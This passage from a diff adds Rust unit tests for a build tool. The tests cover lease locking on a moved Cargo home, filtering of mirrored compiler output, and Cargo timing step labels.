+        let claim = |home: &Path| crate::rust_toolchain::claim_moved_cargo_home(home).map(drop);
+        let scratch = tempfile::tempdir().unwrap();
+        let lease = |name: &str| {
+            let cache = crate::native_cache::Cache::acquire(&scratch.path().join(name)).unwrap();
+            holding_cargo_home(cache, &|_| {}).unwrap().unwrap()
+        };
+        let Some(home) = crate::rust_toolchain::moved_cargo_home() else {
+            return; // The Cargo home moves on Windows only.
+        };
+        struct Cleanup(PathBuf);
+        impl Drop for Cleanup {
+            fn drop(&mut self) {
+                let _ = fs::remove_dir_all(&self.0);
+            }
+        }
+        let _cleanup = Cleanup(home.parent().unwrap().to_path_buf());
+        {
+            let _ntfs = crate::rust_toolchain::TimesTaken::answer(true);
+            let _build = lease("ntfs");
+            claim(&home).expect("nothing is held outside the lease");
+        }
+        let _fat = crate::rust_toolchain::TimesTaken::answer(false);
+        let build = lease("fat");
+        let shared = build.share().unwrap();
+        assert!(matches!(
+            claim(&home),
+            Err(crate::native_cache::Error::Busy)
+        ));
+        drop(build);
+        assert!(
+            matches!(claim(&home), Err(crate::native_cache::Error::Busy)),
+            "a share of the lease holds it too"
+        );
+        drop(shared);
+        claim(&home).unwrap();
+    }
+
+    /// CocofireHD's review of #16806: the old-build cleanup runs under the build's lease and trims
+    /// through a share of it (`Storage::after_build`). With the build's own hold still on the moved
+    /// Cargo home, it could never claim that home. The build lets go first, so the cleanup can;
+    /// a build of another build folder still keeps it.
+    #[test]
+    fn the_cleanup_after_a_build_can_claim_the_moved_cargo_home_the_build_used() {
+        let _guard = scratch_state();
+        let claim = |home: &Path| crate::rust_toolchain::claim_moved_cargo_home(home).map(drop);
+        let scratch = tempfile::tempdir().unwrap();
+        let lease = |name: &str| {
+            let cache = crate::native_cache::Cache::acquire(&scratch.path().join(name)).unwrap();
+            holding_cargo_home(cache, &|_| {}).unwrap().unwrap()
+        };
+        let Some(home) = crate::rust_toolchain::moved_cargo_home() else {
+            return; // The Cargo home moves on Windows only.
+        };
+        struct Cleanup(PathBuf);
+        impl Drop for Cleanup {
+            fn drop(&mut self) {
+                let _ = fs::remove_dir_all(&self.0);
+            }
+        }
+        let _cleanup = Cleanup(home.parent().unwrap().to_path_buf());
+        let _fat = crate::rust_toolchain::TimesTaken::answer(false);
+        for another_build in [false, true] {
+            let other = another_build.then(|| lease("other"));
+            let claimed = std::cell::Cell::new(None);
+            let returned = logged_then(
+                String::clone,
+                Ok(lease("this")),
+                |cache| {
+                    assert!(cache.is_ok());
+                    // While it builds, its hold keeps every cleanup out.
+                    assert!(matches!(
+                        claim(&home),
+                        Err(crate::native_cache::Error::Busy)
+                    ));
+                    Ok::<_, String>(())
+                },
+                |result| result,
+                |cache| {
+                    let trim = cache.share().unwrap();
+                    claimed.set(Some(claim(&home).is_ok()));
+                    drop(trim);
+                },
+            );
+            assert_eq!(returned, Ok(()));
+            assert_eq!(
+                claimed.get(),
+                Some(!another_build),
+                "another build: {another_build}"
+            );
+            drop(other);
+        }
     }
 
     /// #18669: the command line's build of the installed mods whose lease can't be taken (not
@@ -5352,6 +6746,7 @@ mod tests {
             Asked {
                 caller: Caller::CommandLine,
                 back_up: false,
+                diagnostics: Diagnostics::default(),
             },
             |_| {},
             |_| false,
@@ -5728,6 +7123,68 @@ mod tests {
         assert!(ms >= 50, "{log}");
         assert!(log.lines().any(|line| line == "output"), "{log}");
         assert!(!log.contains("Compiling fnr_alpha: "), "{log}");
+    }
+
+    #[cfg(unix)]
+    #[test]
+    fn verbose_mirror_streams_filtered_lines_without_changing_failure_tail() {
+        let _guard = scratch_state();
+        clear_log().unwrap();
+        let script = r#"
+            printf '   Building [=>   ] 1/2: demo\n' >&2
+            printf '\033[K\033[33mwarning\033[0m: unused item\n' >&2
+            printf 'error[E0425]: cannot find value `x`\n' >&2
+            for i in 1 2 3 4 5 6 7 8 9 10 11 12 13; do printf "note: tail line %d\n" "$i" >&2; done
+            exit 101
+        "#;
+        let mut quiet_cmd = Command::new("sh");
+        quiet_cmd.args(["-c", script]);
+        let quiet_err = run_checked_inner(
+            quiet_cmd,
+            "Compiling demo",
+            |_| {},
+            |_| {},
+            None::<fn(std::process::ChildStdout)>,
+        )
+        .unwrap_err();
+        let quiet_log = fs::read_to_string(log_path()).unwrap();
+
+        clear_log().unwrap();
+        let mut verbose_cmd = Command::new("sh");
+        verbose_cmd.args(["-c", script]);
+        let mut mirrored = Vec::new();
+        let verbose_err = run_checked_inner(
+            verbose_cmd,
+            "Compiling demo",
+            |_| {},
+            |kept| mirrored.push(kept.to_owned()),
+            None::<fn(std::process::ChildStdout)>,
+        )
+        .unwrap_err();
+        let verbose_log = fs::read_to_string(log_path()).unwrap();
+
+        assert_eq!(verbose_err.error, quiet_err.error);
+        assert_eq!(verbose_log, quiet_log);
+        assert!(!mirrored.iter().any(|line| line.contains("Building [=>")));
+        assert_eq!(mirrored[0], "warning: unused item");
+        assert_eq!(mirrored[1], "error[E0425]: cannot find value `x`");
+        assert_eq!(
+            mirrored.last().map(String::as_str),
+            Some("note: tail line 13")
+        );
+    }
+
+    #[test]
+    fn timings_step_labels_report_path_or_no_cargo() {
+        let report = PathBuf::from("/tmp/target/cargo-timings/cargo-timing.html");
+        assert_eq!(
+            Step::Timings(Some(report.clone())).label(),
+            format!("Cargo timings: {}", report.display())
+        );
+        assert_eq!(
+            Step::Timings(None).label(),
+            "Cargo timings: no Cargo build ran."
+        );
     }
 }
 
